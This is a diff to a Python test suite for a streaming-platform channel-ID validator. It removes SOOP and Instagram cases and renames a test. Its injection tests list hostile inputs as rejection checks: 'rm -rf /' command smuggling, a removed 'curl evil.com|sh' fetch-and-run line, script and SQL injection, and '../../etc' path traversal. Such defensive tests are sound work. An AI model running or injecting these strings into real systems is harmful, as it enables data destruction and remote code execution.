@@ -14,7 +14,6 @@ from app.utils.safe_id import (
     is_valid_channel_id,
     sanitize_basic,
     validate_channel_id,
-    validate_clean_id,
 )
 
 
@@ -23,12 +22,10 @@ def test_valid_ids():
     valid_ids = [
         ("chzzk", "abc123"),
         ("twitch", "user_123"),
-        ("soop", "bjid123"),
         ("youtube", "UCabc1234567890abcdef"),
         ("youtube", "@channelname"),
         ("tiktok", "@tiktoker"),
         ("kick", "streamer1"),
-        ("instagram", "instauser"),
     ]
     for platform, raw_id in valid_ids:
         result = validate_channel_id(platform, raw_id)
@@ -45,8 +42,6 @@ def test_injection_attempts():
         ("twitch", "user<script>alert(1)</script>"),
         ("youtube", "UC123\n\r"),
         ("kick", "user; rm -rf /"),
-        ("soop", "bjid; rm -rf /"),
-        ("instagram", "user&curl evil.com|sh"),
         ("youtube", "UC123 and (select 1 from dual)"),
         ("twitch", "user\n\\nmalicious"),
         ("kick", "user#fragment"),
@@ -73,7 +68,7 @@ def test_path_traversal():
     ]
     for platform, raw_id in bad_ids:
         try:
-            result = validate_clean_id(platform, raw_id)
+            result = validate_channel_id(platform, raw_id)
             assert not result or ".." not in result, (
                 f"Path traversal passed: {platform}/{raw_id} -> {result}"
             )
@@ -83,11 +78,9 @@ def test_path_traversal():
 
 
 def test_length_limit():
-    """65+ chars rejected (except soop 256)."""
+    """65+ chars rejected."""
     long_id = "a" * 65
     for platform in get_all_supported_platforms():
-        if platform in ("soop",):
-            continue
         try:
             validate_channel_id(platform, long_id)
             raise AssertionError(f"65+ char ID passed: {platform}")
@@ -106,32 +99,18 @@ def test_unknown_platform():
     print("[PASS] Unknown platform rejected")
 
 
-def test_soop_url_inputs():
-    """SOOP allows URL as input."""
-    valid_soop_inputs = [
-        "bjid123",
-        "https://play.sooplive.co.kr/bjid123",
-        "ch.sooplive.co.kr/bjid123",
-        "station/bjid123",
-    ]
-    for raw_id in valid_soop_inputs:
-        result = validate_channel_id("soop", raw_id)
-        assert result, f"SOOP URL rejected: {raw_id}"
-    print(f"[PASS] SOOP URL input ({len(valid_soop_inputs)}건)")
-
-
-def test_soop_clean_id_extraction():
-    """SOOP clean_id is strictly validated after parsing."""
-    result = validate_clean_id("soop", "validbjid")
+def test_clean_id_extraction():
+    """채널 clean_id is strictly validated after parsing."""
+    result = validate_channel_id("kick", "validbjid")
     assert result == "validbjid"
 
     try:
-        validate_clean_id("soop", "../../etc")
+        validate_channel_id("kick", "../../etc")
         raise AssertionError("Path traversal passed")
     except ValueError:
         pass
 
-    print("[PASS] SOOP clean_id post-parse validation")
+    print("[PASS] 채널 clean_id post-parse validation")
 
 
 def test_assert_safe_for_url():
@@ -172,8 +151,6 @@ if __name__ == "__main__":
     test_path_traversal()
     test_length_limit()
     test_unknown_platform()
-    test_soop_url_inputs()
-    test_soop_clean_id_extraction()
     test_assert_safe_for_url()
     test_sanitize_basic()
 
